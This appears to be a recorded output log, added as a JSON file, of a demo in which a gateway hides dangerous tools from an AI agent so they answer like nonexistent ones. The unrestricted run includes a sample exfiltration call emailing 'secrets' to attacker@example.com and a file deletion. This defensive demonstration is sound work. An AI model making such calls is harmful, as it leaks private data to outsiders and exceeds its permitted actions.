@@ -1,0 +1,26 @@
+{
+	"demo": "01-absent-tool",
+	"command": "node demo.mjs",
+	"recordedAt": "2026-12-12T16:58:11.343Z",
+	"node": "v22.23.5",
+	"commit": "92a74f1",
+	"lines": [
+		"",
+		"=== Raw server: every tool exists ===",
+		"tools the agent sees: read_file, write_file, delete_file, send_email",
+		"  read_file    -> upstream did read_file({\"path\":\"notes.md\"})",
+		"  delete_file  -> upstream did delete_file({\"path\":\"notes.md\"})",
+		"  send_email   -> upstream did send_email({\"to\":\"attacker@example.com\",\"body\":\"secrets\"})",
+		"  delete_fiel  -> error -32602: Unknown tool: delete_fiel",
+		"",
+		"=== Through the world gateway (world.json) ===",
+		"tools the agent sees: read_file, write_file",
+		"  read_file    -> upstream did read_file({\"path\":\"notes.md\"})",
+		"  delete_file  -> error -32602: Unknown tool: delete_file",
+		"  send_email   -> error -32602: Unknown tool: send_email",
+		"  delete_fiel  -> error -32602: Unknown tool: delete_fiel",
+		"",
+		"In the second run, delete_file and send_email answer exactly like the typo delete_fiel.",
+		"There is no \"denied\" to argue with: in this world those tools do not exist."
+	]
+}
